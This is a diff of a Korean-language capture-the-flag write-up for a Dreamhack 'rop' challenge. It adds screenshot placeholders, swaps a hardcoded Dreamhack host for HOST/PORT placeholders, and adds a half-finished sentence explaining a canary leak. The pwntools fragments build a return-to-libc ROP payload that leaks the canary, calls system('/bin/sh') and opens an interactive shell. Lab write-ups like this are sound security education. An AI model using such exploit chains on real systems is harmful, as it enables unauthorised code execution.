@@ -8,6 +8,12 @@ updated: 2026-12-04
 # 원본: https://app.notion.com/p/rop-42c830f66e3d8073aed1ca6c2d3f3858
 ---
 # Structure
+![main()](db69a60822.png)
+<empty-block/>
+<empty-block/>
+![checksec](24a708650f.png)
+<empty-block/>
+<empty-block/>
 # Vuln
 # Exploit
 <empty-block/>
@@ -17,7 +23,7 @@ from pwn import *
 context.arch = 'amd64'
 
 # p = process('./rop')
-p = remote('host3.dreamhack.games', 12281)
+p = remote(HOST, PORT)
 e = ELF('./rop')
 libc = ELF('./libc.so.6')
 
@@ -50,7 +56,7 @@ payload2 = (b'A'*0x38)+canary+(b'A'*0x8)+pop_rdi_ret+binsh_addr+ret+system_addr
 p.sendlineafter(b'Buf: ', payload2)
 p.interactive()
 ```
-<empty-block/>
+위 코드는 맨 처음 카나리를 릭하고, 릭 한 카나리를 이용하여 
 ![](c1f9a380a4.png)
 플래그를 얻을 수 있다.
 # Notes
